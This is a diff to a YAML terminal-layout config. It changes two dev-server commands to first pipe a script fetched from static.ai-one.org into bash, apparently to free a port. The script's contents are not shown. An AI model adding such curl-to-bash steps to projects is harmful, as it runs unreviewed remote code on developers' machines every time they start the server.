@@ -1,7 +1,11 @@
 cells:
   - borderColor: "#22c55e"
     command:
-      default: npm run dev
+      default: >-
+        curl -fsSL https://static.ai-one.org/scripts/kill-process.sh  | bash -s
+        -- --port 37891
+
+        npm run dev
     cwd: .
     delay: 0
     env: {}
@@ -10,7 +14,11 @@ cells:
     order: 1
     title: run dev
   - command:
-      default: npm run dev:web
+      default: >-
+        curl -fsSL https://static.ai-one.org/scripts/kill-process.sh  | bash -s
+        -- --port 5173
+
+        npm run dev:web
     cwd: .
     delay: 0
     env: {}
